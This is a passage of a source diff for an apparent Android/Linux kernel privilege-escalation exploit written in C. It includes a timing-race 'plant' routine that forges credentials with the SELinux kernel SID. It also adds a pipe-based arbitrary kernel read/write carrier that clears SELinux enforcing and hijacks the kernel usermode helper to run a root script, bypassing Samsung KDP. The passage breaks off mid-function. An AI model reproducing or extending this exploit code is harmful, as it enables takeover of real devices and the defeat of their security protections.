+{
+    (void)ctx;
+    return read_sig_enforce_quiet() == 0 ? 1 : 0;
+}
+
+/* The timing stamps, read parent-side from the shared stage page. */
+static struct timer_timing plant_timing(void)
+{
+    struct timer_timing t;
+
+    memset(&t, 0, sizeof(t));
+    if (!g_stage_page)
+        return t;
+    return timer_timing_eval(g_arm_mode,
+                             atomic_load(&g_stage_page->d_phase),
+                             atomic_load(&g_stage_page->t_leader_d),
+                             atomic_load(&g_stage_page->t_h1_end),
+                             atomic_load(&g_stage_page->t_h2_arm),
+                             atomic_load(&g_stage_page->t_h2_queued),
+                             atomic_load(&g_stage_page->t_crash_flag),
+                             atomic_load(&g_stage_page->t_leader_gone),
+                             atomic_load(&g_stage_page->t_h2_end),
+                             atomic_load(&g_stage_page->t_kill),
+                             g_order_wait_b_ns);
+}
+
+static void log_timing_miss(int tag, const struct timer_timing *t)
+{
+    logf("[verify] plant%d timing-miss hold-short hold_us=%llu lever_us=%llu "
+         "margin_us=%lld exit_files=%d\n",
+         tag, t->hold_ns / 1000ull, t->lever_ns / 1000ull,
+         t->margin_ns / 1000, g_exit_files);
+}
+
+static void log_timing_unreturned(int tag, const struct timer_timing *t)
+{
+    logf("[verify] plant%d timing-miss hold-unreturned lever_us=%llu "
+         "exit_files=%d\n",
+         tag, t->lever_ns / 1000ull, g_exit_files);
+}
+
+static void log_timing_terminal(const struct timer_timing *t)
+{
+    if (g_timing_terminal_logged)
+        return;
+    g_timing_terminal_logged = 1;
+    if (t->hold_unreturned)
+    {
+        logf("[!] timing: hold-unreturned at zombie (second hold not "
+             "returned; lever_us=%llu exit_files=%d)\n",
+             t->lever_ns / 1000ull, g_exit_files);
+        return;
+    }
+    if (g_exit_fixed)
+        logf("[!] timing: hold-short, exit_files fixed at %d "
+             "(hold_us=%llu lever_us=%llu)\n",
+             g_exit_files, t->hold_ns / 1000ull, t->lever_ns / 1000ull);
+    else
+        logf("[!] timing: hold-short, retune exhausted "
+             "(hold_us=%llu lever_us=%llu exit_files=%d)\n",
+             t->hold_ns / 1000ull, t->lever_ns / 1000ull, g_exit_files);
+}
+
+/* A timing-rejected plant: the readback probe (if a reap could have written)
+ * wins as ground truth; otherwise retune the exit lever in auto mode.
+ * Returns 1 = accept as landed, 0 = retry. */
+static int timing_after_reject(const struct plant_res *r,
+                               stage_probe_fn probe, void *ctx)
+{
+    if (r->timing.hold_unreturned)
+        return 0;
+    if (r->reaped && probe && probe(ctx) == 1)
+    {
+        logf("[verify] plant readback=landed (timing predictor contradicted; "
+             "readback wins; exit_files=%d)\n", g_exit_files);
+        return 1;
+    }
+    if (TRIGGER == TRIGGER_KILLABLE && !g_exit_fixed &&
+        g_retune_count < (int)TIMER_RETUNE_MAX)
+    {
+        int nf = timer_lever_retune(g_exit_files, r->timing.hold_ns,
+                                    r->timing.lever_ns, g_order_wait_b_ns);
+
+        if (nf != g_exit_files)
+        {
+            logf("[verify] retune exit_files %d->%d (hold_us=%llu lever_us=%llu "
+                 "margin_us=%lld)\n", g_exit_files, nf,
+                 r->timing.hold_ns / 1000ull, r->timing.lever_ns / 1000ull,
+                 r->timing.margin_ns / 1000);
+            g_exit_files = nf;
+            g_retune_count++;
+        }
+    }
+    return 0;
+}
+
 static int stage_write(unsigned long long target, int mode,
                        const char *what, unsigned char *raw,
-                       struct plant_res *out)
+                       struct plant_res *out,
+                       stage_probe_fn probe, void *probe_ctx)
 {
     struct plant_res r;
+    struct timer_timing last = {0};
+    int last_miss = 0;
 
     for (int attempt = 1; attempt <= g_stage_attempts; attempt++)
     {
@@ -3649,8 +4089,30 @@ static int stage_write(unsigned long long target, int mode,
             logf("[-] stage %s failed\n", what);
             return -1;
         }
+        if (r.timing_miss)
         {
-            int next = (TRIGGER == TRIGGER_KILLABLE && g_order)
+            last = r.timing;
+            last_miss = 1;
+            /* hold-unreturned has no measured hold and no retunable lever:
+             * fail closed at once (terminal line below, then park). */
+            if (r.timing.hold_unreturned)
+                break;
+            if (timing_after_reject(&r, probe, probe_ctx))
+            {
+                if (out)
+                    *out = r;
+                return 0;
+            }
+        }
+        else
+        {
+            /* The final failing plant was not a timing miss. */
+            last_miss = 0;
+        }
+        {
+            /* A hold-short miss says nothing about the arm: keep it. */
+            int next = (TRIGGER == TRIGGER_KILLABLE && g_order &&
+                        !r.timing_miss)
                            ? timer_arm_next(g_arm_mode, r.outcome, r.d_phase)
                            : g_arm_mode;
 
@@ -3663,6 +4125,8 @@ static int stage_write(unsigned long long target, int mode,
                 g_arm_mode = next;
         }
     }
+    if (last_miss)
+        log_timing_terminal(&last);
     logf("[-] stage %s exhausted retries\n", what);
     return -1;
 }
@@ -3671,10 +4135,14 @@ static int stage_write(unsigned long long target, int mode,
  * The module's cred hook evaluates only an untagged task, so the victim must
  * be untagged before any credential write: without this the plant lands and
  * the child dies at its next syscall return with euid or fsuid 0 (measured
- * E1, qemu-timer/excerpts). Both endgames clear here, through the plant. */
+ * E1, qemu-timer/excerpts). Both endgames clear here, through the plant.
+ * The shared policy writes ONLY the flags word (tag A + the syscall-tracepoint
+ * bit); tag B is deliberately left untouched because its aligned window is
+ * thread_info.cpu on 6.x and thread_info.scs_sp on 5.10. */
 static int vrko_stage_write_zero(void *ctx, unsigned long long addr, const char *what)
 {
-    return stage_write(addr, 0, what, (unsigned char *)ctx, NULL) == 0 ? 0 : -1;
+    return stage_write(addr, 0, what, (unsigned char *)ctx, NULL, NULL,
+                       NULL) == 0 ? 0 : -1;
 }
 
 static int vrko_clear_child(unsigned char *raw, const char *release)
@@ -3704,8 +4172,7 @@ static int vrko_clear_child(unsigned char *raw, const char *release)
         logf("[+] vr.ko tags cleared (task=%#llx)\n", g_child_task);
         return 0;
     }
-    logf("[-] vr.ko tag clear failed (phase=%s)\n",
-         st == VRKO_CLEAR_FLAGS_FAILED ? "flags" : "tagB");
+    logf("[-] vr.ko tag clear failed\n");
     return -1;
 }
 
@@ -4140,9 +4607,32 @@ static void plant_env_init(void)
      * killable it is the ordered release's first hold. */
     g_gate_env = (TRIGGER == TRIGGER_CORE_STATE) ||
                  (TRIGGER == TRIGGER_KILLABLE);
-    /* The exit-work lever's per-trigger default; the env below overrides. */
-    g_exit_files = (TRIGGER == TRIGGER_KILLABLE) ? KILLABLE_EXIT_FILES
-                                                 : EXIT_FILES_DEFAULT;
+    /* The exit-work lever is resolved once per run (first plant): env
+     * TIMER_EXIT_FILES > compiled per-trigger default; an explicit env value
+     * is fixed, the default is auto and may be retuned down in-run by the
+     * timing verifier.  Later plants keep the current (possibly retuned)
+     * value. */
+    if (!g_exit_files_inited)
+    {
+        g_exit_files = (TRIGGER == TRIGGER_KILLABLE) ? KILLABLE_EXIT_FILES
+                                                     : EXIT_FILES_DEFAULT;
+        g_exit_fixed = 0;
+        if ((e = getenv("TIMER_EXIT_FILES")))
+        {
+            int v = atoi(e);
+
+            if (v >= 0 && v <= EXIT_FILES_MAX)
+            {
+                g_exit_files = v;
+                g_exit_fixed = 1;
+            }
+        }
+        g_exit_files_inited = 1;
+        if (g_exit_fixed)
+            logf("[+] exit lever: manual %d (fixed)\n", g_exit_files);
+        else
+            logf("[+] exit lever: auto seed=%d (retunable)\n", g_exit_files);
+    }
     g_spray_idle = (TRIGGER == TRIGGER_CORE_STATE);
     g_leader_away = (TRIGGER == TRIGGER_CORE_STATE);
     g_kill_dump = (TRIGGER == TRIGGER_CORE_STATE);
@@ -4189,16 +4679,10 @@ static void plant_env_init(void)
         if (v >= 256 && v <= 60000)
             g_vma_count = v;
     }
-    /* The ordered-release constants are internal and bounded (the plan's B and
-     * the exit-work amount); these overrides exist for the device series and
-     * the checker, not as user-facing knobs. */
-    if ((e = getenv("TIMER_EXIT_FILES")))
-    {
-        int v = atoi(e);
-
-        if (v >= 0 && v <= EXIT_FILES_MAX)
-            g_exit_files = v;
-    }
+    /* The ordered-release constants are internal and bounded (the plan's B;
+     * TIMER_EXIT_FILES was resolved once with the lever above); these
+     * overrides exist for the device series and the checker, not as
+     * user-facing knobs. */
     if ((e = getenv("TIMER_ORDER_B_US")))
     {
         unsigned long long v = strtoull(e, NULL, 10) * 1000ull;
@@ -4749,6 +5233,19 @@ static void run_plant(unsigned long long target, int tag, int mode,
     pfn = (V - g_base) >> 12;
     slab_pfn = pfn & ~1ULL;
     g_slide = site0 - STATIC_TIMER_SITE;
+    g_slide_known = 1;
+    /* Consistency assertion: the site passed the adjusted low21 filter, so the
+     * full slide's low 21 bits must equal the calibrated one. */
+    if ((g_slide & TIMER_MATCH_MASK) != g_slide_low21)
+    {
+        trace_stop();
+        plant_kill_group(T);
+        waitpid(T, NULL, 0);
+        logf("[-] plant%d slide mismatch site=%#llx slide=%#llx low21=%#llx "
+             "want=%#llx\n", tag, site0, g_slide, g_slide & TIMER_MATCH_MASK,
+             g_slide_low21);
+        return;
+    }
 
     {
         size_t off = (size_t)((V & 0x1fff) + g_timer_node_off);
@@ -4766,7 +5263,14 @@ static void run_plant(unsigned long long target, int tag, int mode,
             size_t blob = 0, cand[] = {0x1f00, 0x1000, 0x1800, 0x800,
                                        0x100, 0x0};
             size_t cred_end = 0x10; /* usage + uid/gid */
+            /* The fake security blob must cover the SELinux struct at its
+             * runtime LSM offset (security_blob) and its sid field. */
+            size_t blob_need = (size_t)g_cred.security_blob +
+                               g_cred.sid_offset + 4;
             int fit = 0;
+
+            if (blob_need < 8)
+                blob_need = 8;
 
 #define CRED_END(offset, size)                                                \
     do                                                                        \
@@ -4801,9 +5305,9 @@ static void run_plant(unsigned long long target, int tag, int mode,
             {
                 size_t b = cand[i];
 
-                if (b + 0x40 > 0x2000)
+                if (b + blob_need > 0x2000)
                     continue;
-                if (b + 0x40 <= off || off + cred_end <= b)
+                if (b + blob_need <= off || off + cred_end <= b)
                 {
                     blob = b;
                     fit = 1;
@@ -4844,9 +5348,15 @@ static void run_plant(unsigned long long target, int tag, int mode,
                     INIT_UCOUNTS_STATIC + g_slide;
             *(unsigned long long *)(payload + off + g_cred.group_info_offset) =
                 INIT_GROUPS_STATIC + g_slide;
-            *(unsigned int *)(payload + blob) = SELINUX_SID_KERNEL; /* osid */
-            *(unsigned int *)(payload + blob + g_cred.sid_offset) =
-                SELINUX_SID_KERNEL;
+            /* The composite LSM cred blob is assigned in CONFIG_LSM order:
+             * cred->security + security_blob is the SELinux cred blob. Bytes
+             * before it belong to another LSM (Landlock's domain pointer at
+             * offset 0) and stay zero: a NULL domain is a valid task with no
+             * Landlock ruleset. */
+            *(unsigned int *)(payload + blob + g_cred.security_blob) =
+                SELINUX_SID_KERNEL; /* osid */
+            *(unsigned int *)(payload + blob + g_cred.security_blob +
+                              g_cred.sid_offset) = SELINUX_SID_KERNEL;
             logf("[+] plant%d fake cred off=%#zx blob=%#zx sec=%#llx\n",
                  tag, off, blob, page + blob);
         }
@@ -4925,9 +5435,73 @@ static void run_plant(unsigned long long target, int tag, int mode,
             logf("[+] plant%d selinux ptr value=%#llx page=%#llx px=%#zx\n",
                  tag, P, page, px);
         }
+        else if (mode == 4)
+        {
+            /* Pipe verify plant: the erase writes the node address into
+             * pipe_inode_info.bufs and the payload page carries a crafted
+             * pipe_buffer at bufs[1] (node + 0x28) that reads a marker page. */
+            unsigned long long node = V + g_timer_node_off;
+            size_t arr = off + PIPE_RW_MAGIC_OFF;
+
+            if (!g_kdp.active || arr + g_kdp.facts.buffer_size > 0x2000 ||
+                arr + g_kdp.facts.buffer_size > SOCKBUF || !g_kdp.verify_page)
+            {
+                logf("[-] plant%d pipe verify: no room (off=%#zx)\n", tag, off);
+                plant_kill_group(T);
+                waitpid(T, NULL, 0);
+                free(payload);
+                payload = NULL;
+                res->retry = 1;
+                res->outcome = TIMER_PLANT_RETRY_OTHER;
+                return;
+            }
+            build_payload(payload, off, node, target);
+            pipe_rw_put_entry(&g_kdp.facts, payload + arr, g_kdp.prw.ops_va,
+                              g_kdp.verify_page, g_kdp.verify_off,
+                              g_kdp.verify_len, 0);
+            logf("[+] plant%d pipe verify node=%#llx page=%#llx off=%#x "
+                 "len=%#x arr=%#zx\n", tag, node, g_kdp.verify_page,
+                 g_kdp.verify_off, g_kdp.verify_len, arr);
+        }
+        else if (mode == 5)
+        {
+            /* Pipe install plant: erase writes marker_va into target
+             * (pipe_inode_info.bufs). The marker page is shaped as the fake
+             * next node (P -> rb_right = node) below, before the spray. */
+            if (!g_kdp.active || !g_kdp.prw.marker_va)
+            {
+                logf("[-] plant%d pipe install: no marker page\n", tag);
+                plant_kill_group(T);
+                waitpid(T, NULL, 0);
+                free(payload);
+                payload = NULL;
+                res->retry = 1;
+                res->outcome = TIMER_PLANT_RETRY_OTHER;
+                return;
+            }
+            build_payload(payload, off, g_kdp.prw.marker_va, target);
+            logf("[+] plant%d pipe install value=%#llx target=%#llx "
+                 "node=%#llx\n", tag, g_kdp.prw.marker_va, target,
+                 V + g_timer_node_off);
+        }
         else
         {
             build_payload(payload, off, 0, target);
+        }
+        if (mode == 5)
+        {
+            unsigned long long node = V + g_timer_node_off;
+            unsigned char *m = g_kdp.prw.marker;
+
+            if (m)
+            {
+                unsigned long long zero = 0;
+
+                memcpy(m + 0x00, &zero, 8);
+                memcpy(m + 0x08, &node, 8);
+                memcpy(m + 0x10, &zero, 8);
+                __sync_synchronize();
+            }
         }
         slab_usage("pre-exec");
         logf("[+] plant%d V=%#llx A=%#llx pfn=%#llx slab=%#llx slide=%#llx "
@@ -5113,6 +5687,57 @@ static void run_plant(unsigned long long target, int tag, int mode,
         logf("[+] plant%d go->zombie %ld ms\n", tag, now_ms() - t_go);
     if (g_log_on_victim)
         pin_role(g_cpus.log, "main");
+    /*
+     * The timing verifier, early at the zombie point (timer-timing-
+     * verifier-plan.md §3.3).  On the killable trigger two fail-closed
+     * classes are decided here:
+     *   - hold-short (kill >= h2e): the second hold returned before the
+     *     killer's SIGKILL, so the exec read was granted and the successful
+     *     exec already dequeued the timers; only this class is retunable;
+     *   - hold-unreturned (kill && !h2e): the target is already a zombie
+     *     while the second hold has not returned.  The hold was not granted
+     *     over the target's exit (the gate helper is a separate CLONE_VM
+     *     process that may stamp h2e only later), so the late reap-time h2e
+     *     must not be used to accept the plant; fail closed and do not
+     *     retune (no measured hold).
+     * Both fail closed before the burst: no spray, no waitpid, zombie held
+     * like a burst miss, so cleanup_timerqueue() is never entered.
+     */
+    if (TRIGGER == TRIGGER_KILLABLE && si.si_code == CLD_KILLED)
+    {
+        struct timer_timing t = plant_timing();
+
+        if (t.hold_short || t.hold_unreturned)
+        {
+            atomic_store(&g_burst, 1);
+            atomic_store(&g_stop_spray, 1);
+            atomic_store(&g_burst2, 1);
+            for (int i = 0; i < SPRAY_THREADS; i++)
+                pthread_join(th[i], NULL);
+            trace_stop();
+            if (t.hold_unreturned)
+                log_timing_unreturned(tag, &t);
+            else
+                log_timing_miss(tag, &t);
+            res->timing_miss = 1;
+            res->timing = t;
+            res->reaped = 0;
+            res->retry = 1;
+            res->outcome = TIMER_PLANT_EXEC_SUCCEEDED_KILLED;
+            res->arm = g_arm_mode;
+            if (g_stage_page)
+            {
+                res->d_phase = atomic_load(&g_stage_page->d_phase);
+                res->kill_reason = atomic_load(&g_stage_page->kill_reason);
+            }
+            g_held++;
+            free(payload);
+            logf("[-] plant%d timing %s; holding zombie%s\n", tag,
+                 t.hold_unreturned ? "hold-unreturned" : "hold-short",
+                 t.hold_unreturned ? ", not retunable" : ", retryable");
+            return;
+        }
+    }
     /*
      * The killable trigger dies by the killer's SIGKILL; the core_state
      * trigger dies by the coredump's zap of the shared mm (the crash signal),
@@ -5339,6 +5964,34 @@ static void run_plant(unsigned long long target, int tag, int mode,
         wr(TR "/tracing_on", "0"); /* freeze the reap's probe records */
     logf("[+] plant%d reaped status=%#x\n", tag, st);
     log_plant_stage(tag, "reap");
+    {
+        /* Backstop for a zombie whose stamps were incomplete at the early
+         * check.  The reap has already run here; a hold-short plant is safe
+         * to reject because the lock was free at the read, the exec
+         * succeeded and the timers are already dequeued. */
+        struct timer_timing t = plant_timing();
+
+        if (t.hold_short)
+        {
+            log_timing_miss(tag, &t);
+            res->timing_miss = 1;
+            res->timing = t;
+            res->reaped = 1;
+            res->retry = 1;
+            res->outcome = TIMER_PLANT_EXEC_SUCCEEDED_KILLED;
+            res->arm = g_arm_mode;
+            if (g_stage_page)
+            {
+                res->d_phase = atomic_load(&g_stage_page->d_phase);
+                res->kill_reason = atomic_load(&g_stage_page->kill_reason);
+            }
+            logf("[-] plant%d timing hold-short (reap backstop); retryable\n",
+                 tag);
+            free(payload);
+            return;
+        }
+    }
+    res->reaped = 1;
     res->A = V + g_timer_node_off;
     res->ok = 1;
     res->outcome = TIMER_PLANT_OK;
@@ -5353,6 +6006,395 @@ static void run_plant(unsigned long long target, int tag, int mode,
  * and reports readiness on fd 4.  On success it returns the cred address and
  * hands the pipe fds to the caller.
  */
+/* --- KDP-safe mode: pipe R/W carrier + UMH endgame -------------------------
+ * docs/analysis/pipe-rw-carrier-plan.md. One plant writes marker_va into our
+ * own pipe's pipe_inode_info.bufs (after a verify plant proves the marker
+ * PFN through the pipe); the pipe then gives arbitrary kernel R/W used to
+ * patch a static work item and run the root script through the kernel's own
+ * usermode helper. No credential write, so KDP does not apply. */
+#ifndef SYS_add_key
+#define SYS_add_key 217
+#endif
+#ifndef SYS_keyctl
+#define SYS_keyctl 219
+#endif
+
+static int kdp_io_read(void *ctx, uint64_t addr, uint64_t *out)
+{
+    return pipe_rw_read64((struct pipe_rw *)ctx, addr, out) == 0 ? 0 : -1;
+}
+
+static int kdp_io_write(void *ctx, uint64_t addr, uint64_t value)
+{
+    return pipe_rw_write64((struct pipe_rw *)ctx, addr, value) == 0 ? 0 : -1;
+}
+
+static int kdp_read_file(const char *path, char *buf, size_t cap)
+{
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    ssize_t n;
+
+    if (fd < 0 || cap == 0) return 0;
+    n = read(fd, buf, cap - 1);
+    close(fd);
+    if (n <= 0) return 0;
+    buf[n] = 0;
+    return (int)n;
+}
+
+static int kdp_module_loaded(void)
+{
+    char buf[4096];
+    int n = kdp_read_file("/proc/modules", buf, sizeof buf);
+
+    return n > 0 &&
+           (strncmp(buf, "kernelsu ", 9) == 0 ||
+            strstr(buf, "\nkernelsu ") != NULL);
+}
+
+static int kdp_enforce_is_one(void)
+{
+    char b[8];
+    int n = kdp_read_file("/sys/fs/selinux/enforce", b, sizeof b);
+
+    return n > 0 && b[0] == '1';
+}
+
+static int kdp_trigger(int host_kind)
+{
+    if (host_kind == 1)
+    {
+        int fd = open("/dev/binderfs/binder", O_RDWR | O_CLOEXEC);
+
+        if (fd < 0) fd = open("/dev/binder", O_RDWR | O_CLOEXEC);
+        if (fd < 0)
+        {
+            logf("[!] kdp: no binder device errno=%d\n", errno);
+            return 0;
+        }
+        logf("[+] kdp: binder trigger\n");
+        close(fd);
+        return 1;
+    }
+    if (host_kind == 2)
+    {
+        long key = syscall(SYS_add_key, "user", "ghostlock", "x", 1,
+                           -2 /* KEY_SPEC_PROCESS_KEYRING */);
+
+        if (key < 0)
+        {
+            logf("[!] kdp: add_key failed errno=%d\n", errno);
+            return 0;
+        }
+        logf("[+] kdp: key_gc trigger key=%ld\n", key);
+        (void)syscall(SYS_keyctl, 3 /* KEYCTL_REVOKE */, key, 0, 0, 0);
+        return 1;
+    }
+    return 0;
+}
+
+static int kdp_plant_once(unsigned long long target, int mode,
+                          struct plant_res *res, unsigned char *raw)
+{
+    for (int a = 0; a < 3; a++)
+    {
+        memset(res, 0, sizeof(*res));
+        run_plant(target, 1, mode, res, raw);
+        if (res->ok) return 0;
+        if (!res->retry) return -1;
+        if (res->timing_miss && res->timing.hold_unreturned) return -1;
+    }
+    return -1;
+}
+
+static int kdp_main(struct timer_profile *profile, unsigned char *raw)
+{
+    struct pipe_rw_facts f;
+    struct pipe_rw *prw = &g_kdp.prw;
+    struct plant_res r;
+    struct umh_core_facts core;
+    struct umh_core_io io;
+    char err[256] = {0};
+    char logbuf[16384];
+    unsigned long long image_runtime, static_load, phys_slide;
+    unsigned long long scratch_va, selinux_va;
+    uint64_t path_va, script_va, envp_va;
+    int verified = 0, installed = 0, triggered = 0, summary = 0;
+    int log_n = 0;
+    const char *log_path = "/data/local/tmp/.timer_kdp.log";
+    static const char s_path[] = "/system/bin/sh";
+    static const char s_script[] = "/data/local/tmp/ksu_stage.sh";
+    static const char s_env0[] = "PATH=/system/bin:/system/xbin:/vendor/bin";
+    static const char s_env1[] = "HOME=/";
+    static const char s_env2[] = "TMPDIR=/data/local/tmp";
+    static const char s_env3[] = "ANDROID_DATA=/data";
+    static const char s_env4[] = "ANDROID_ROOT=/system";
+
+    if (!profile->has_pipe || !profile->umh.present ||
+        !profile->has_scratch || !profile->has_image_base ||
+        !profile->has_phys_load || !g_slide_known)
+    {
+        logf("[-] kdp: profile lacks the pipe/umh/scratch/image/phys facts\n");
+        return 1;
+    }
+    memset(&f, 0, sizeof f);
+    f = profile->pipe;
+    image_runtime = profile->image_base + g_slide;
+    static_load = profile->phys_load;
+    phys_slide = ((g_slide & TIMER_MATCH_MASK) -
+                  (static_load & TIMER_MATCH_MASK)) &
+                 TIMER_MATCH_MASK;
+    f.image_base = image_runtime;
+    f.image_phys_load = static_load + phys_slide;
+    if (!g_base) return 1;
+    f.phys_offset = f.page_offset_base - g_base;
+    f.image_window = 0x4000000ULL;
+    logf("[+] kdp: image_runtime=%#llx slide=%#llx phys_load=%#llx "
+         "phys_offset=%#llx ops=%#llx\n", image_runtime, g_slide,
+         f.image_phys_load, f.phys_offset,
+         pipe_rw_ops_va(&f));
+
+    /* The timer route starts under enforcing SELinux, where a Samsung policy
+     * can deny the shell read of the tracefs event `id` files; the page
+     * event id discovered by pairing is the same type the trace records
+     * carry. */
+    prw->trace_scope = &g_trace_scope;
+    if (pipe_rw_prepare_hinted(prw, &f, g_t_page_alloc, 0, err,
+                               sizeof err) != 0)
+    {
+        pipe_rw_trace_off(prw);
+        logf("[-] kdp: pipe prepare failed: %s\n", err);
+        return 1;
+    }
+    pipe_rw_trace_off(prw);
+    g_kdp.facts = f;
+    g_kdp.active = 1;
+    logf("[+] kdp: pipe_info=%#llx ring=%#llx marker=%#llx cands=%d "
+         "ops=%#llx\n", prw->pipe_info, prw->orig_bufs, prw->marker_va,
+         prw->cand_count, prw->ops_va);
+
+    /* Verify each marker candidate with a verify plant (bufs = node address;
+     * the payload page's fake pipe_buffer reads the candidate page). */
+    for (int c = 0; c < prw->cand_count && !verified; c++)
+    {
+        unsigned long long cand_va = pipe_rw_pfn_va(&f, prw->cand_pfn[c]);
+        unsigned long long page =
+            cand_va ? pipe_rw_page_of_va(&f, cand_va) : 0;
+        uint64_t magic = PIPE_RW_MAGIC;
+
+        if (!cand_va || !page) continue;
+        g_kdp.verify_page = page;
+        g_kdp.verify_off = PIPE_RW_MAGIC_OFF;
+        g_kdp.verify_len = 0x1000u - PIPE_RW_MAGIC_OFF;
+        memcpy(prw->marker + PIPE_RW_MAGIC_OFF, &magic, 8);
+        __sync_synchronize();
+        logf("[+] kdp: verify candidate %d pfn=%#llx va=%#llx page=%#llx\n",
+             c, prw->cand_pfn[c], cand_va, page);
+        if (kdp_plant_once(prw->pipe_info + f.bufs, 4, &r, raw) != 0)
+        {
+            logf("[!] kdp: verify plant failed candidate %d\n", c);
+            continue;
+        }
+        {
+            unsigned long long val = 0;
+            ssize_t rn = read(prw->pipefd[0], &val, sizeof val);
+
+            logf("[i] kdp: verify read n=%zd val=%#llx want=%#llx\n", rn, val,
+                 (unsigned long long)PIPE_RW_MAGIC);
+            if (rn == (ssize_t)sizeof(val) && val == PIPE_RW_MAGIC)
+            {
+                if (pipe_rw_select_candidate(prw, c) == 0)
+                    verified = 1;
+            }
+        }
+    }
+    if (!verified)
+    {
+        logf("[-] kdp: no marker candidate verified (%d)\n", prw->cand_count);
+        park_forever("kdp marker verify failed");
+    }
+    logf("[+] kdp: marker verified va=%#llx\n", prw->marker_va);
+
+    for (int a = 0; a < 3 && !installed; a++)
+    {
+        logf("[+] kdp: install plant %d/3 target=%#llx value=%#llx\n", a + 1,
+             pipe_rw_install_target(prw), prw->marker_va);
+        if (kdp_plant_once(pipe_rw_install_target(prw), 5, &r, raw) == 0 &&
+            pipe_rw_probe(prw))
+            installed = 1;
+        else
+            logf("[!] kdp: install attempt %d missed\n", a + 1);
+    }
+    if (!installed)
+    {
+        logf("[-] kdp: pipe install failed\n");
+        park_forever("kdp pipe install failed");
+    }
+    pipe_rw_marker_reset(prw);
+    logf("[+] kdp: pipe carrier armed; pipe R/W active\n");
+
+    /* Scratch strings, argv/envp arrays and completion (direct-map alias of
+     * the image's anchor scratch page). */
+    scratch_va = pipe_rw_direct_of_va(&f, image_runtime + profile->scratch_image);
+    if (!scratch_va)
+    {
+        logf("[-] kdp: scratch alias unresolved\n");
+        if (pipe_rw_restore(prw) != 0) park_forever("kdp restore failed");
+        return 1;
+    }
+    path_va = scratch_va + 0x400;
+    script_va = scratch_va + 0x420;
+    envp_va = scratch_va + 0x600;
+    {
+        int ok = pipe_rw_write(prw, path_va, s_path, sizeof s_path) == 0 &&
+                 pipe_rw_write(prw, script_va, s_script, sizeof s_script) == 0 &&
+                 pipe_rw_write(prw, scratch_va + 0x440, s_env0,
+                               sizeof s_env0) == 0 &&
+                 pipe_rw_write(prw, scratch_va + 0x480, s_env1,
+                               sizeof s_env1) == 0 &&
+                 pipe_rw_write(prw, scratch_va + 0x4a0, s_env2,
+                               sizeof s_env2) == 0 &&
+                 pipe_rw_write(prw, scratch_va + 0x4c0, s_env3,
+                               sizeof s_env3) == 0 &&
+                 pipe_rw_write(prw, scratch_va + 0x4e0, s_env4,
+                               sizeof s_env4) == 0;
+        uint64_t envp[6];
+
+        envp[0] = scratch_va + 0x440;
+        envp[1] = scratch_va + 0x480;
+        envp[2] = scratch_va + 0x4a0;
+        envp[3] = scratch_va + 0x4c0;
+        envp[4] = scratch_va + 0x4e0;
+        envp[5] = 0;
+        for (int i = 0; i < 6 && ok; i++)
+            if (pipe_rw_write64(prw, envp_va + (unsigned)i * 8,
+                                envp[i]) != 0)
+                ok = 0;
+        if (!ok)
+        {
+            logf("[-] kdp: scratch write failed\n");
+            if (pipe_rw_restore(prw) != 0)
+                park_forever("kdp restore failed");
+            return 1;
+        }
+    }
+
+    /* SELinux: one R/W byte clears enforcing (initialized/policy untouched);
+     * the handoff core's restore_enforce puts enforcing back. */
+    selinux_va = profile->kb.selinux_state + g_slide +
+                 g_selinux_enforcing_off;
+    {
+        unsigned char zero = 0, back = 0xff;
+
+        if (pipe_rw_write(prw, selinux_va, &zero, 1) != 0 ||
+            pipe_rw_read(prw, selinux_va, &back, 1) != 0 || back != 0)
+            logf("[!] kdp: selinux enforce byte write failed (back=%#x)\n",
+                 back);
+        else
+            logf("[+] kdp: selinux enforcing byte cleared\n");
+    }
+
+    g_kdp_log_path = log_path;
+    unlink(log_path);
+    if (write_kdp_script() != 0)
+    {
+        logf("[-] kdp: cannot write handoff script\n");
+        if (pipe_rw_restore(prw) != 0) park_forever("kdp restore failed");
+        return 1;
+    }
+
+    memset(&core, 0, sizeof core);
+    core.exec_work = profile->umh.exec_work;
+    core.work_func = profile->umh.work_func;
+    core.sub_complete = profile->umh.sub_complete;
+    core.sub_path = profile->umh.sub_path;
+    core.sub_argv = profile->umh.sub_argv;
+    core.sub_envp = profile->umh.sub_envp;
+    core.sub_wait = profile->umh.sub_wait;
+    core.sub_init = profile->umh.sub_init;
+    core.sub_cleanup = profile->umh.sub_cleanup;
+    core.comp_task_list = profile->umh.comp_task_list;
+    core.host.symbol = profile->umh.host_symbol;
+    core.host.restorable = 1;
+    for (int i = 0; i < 8; i++)
+    {
+        core.host.has[i] = profile->umh.host_has[i];
+        core.host.original[i] = profile->umh.host_original[i];
+    }
+    io.ctx = prw;
+    io.read64 = kdp_io_read;
+    io.write64 = kdp_io_write;
+    if (umh_core_queue(&io, &core, image_runtime, path_va, path_va, script_va,
+                       0, scratch_va + 0x200, scratch_va + 0x300,
+                       envp_va) != 0)
+    {
+        logf("[-] kdp: host patch failed; restoring\n");
+        umh_core_restore(&io, &core, image_runtime);
+        if (pipe_rw_restore(prw) != 0) park_forever("kdp restore failed");
+        return 1;
+    }
+    logf("[+] kdp: host=%s patched (work.func=%#llx)\n",
+         profile->umh.host_kind == 1 ? "binder" : "key_gc",
+         image_runtime + core.exec_work);
+
+    triggered = kdp_trigger(profile->umh.host_kind);
+    if (triggered)
+    {
+        for (int i = 0; i < 600; i++)
+        {
+            {
+                /* Keep the last successful read: once the handoff core
+                 * restores enforcing, a later read of the helper's log file
+                 * can be denied and must not discard the summary line. */
+                char tmp[16384];
+                int tn = kdp_read_file(log_path, tmp, sizeof tmp);
+
+                if (tn > 0)
+                {
+                    memcpy(logbuf, tmp, (size_t)tn);
+                    log_n = tn;
+                }
+            }
+            if (log_n > 0 && strstr(logbuf, "HANDOFF-SUMMARY"))
+            {
+                summary = 1;
+                if (kdp_enforce_is_one()) break;
+            }
+            if (i == 100 && !summary)
+                logf("[i] kdp: waiting for the helper handoff\n");
+            usleep(100000);
+        }
+    }
+    umh_core_restore(&io, &core, image_runtime);
+    if (pipe_rw_restore(prw) != 0)
+    {
+        logf("[-] kdp: bufs restore failed; parking\n");
+        for (;;) pause();
+    }
+    logf("[+] kdp: host restored, pipe bufs restored\n");
+    logf("[+] kdp: enforce=%d after handoff\n", kdp_enforce_is_one());
+    if (log_n > 0)
+        logf("[i] kdp: helper log:\n%s\n", logbuf);
+    {
+        int ok = (log_n > 0 &&
+                  strstr(logbuf, "HANDOFF-SUMMARY handoff=ok") != NULL) ||
+                 kdp_module_loaded();
+
+        if (ok)
+        {
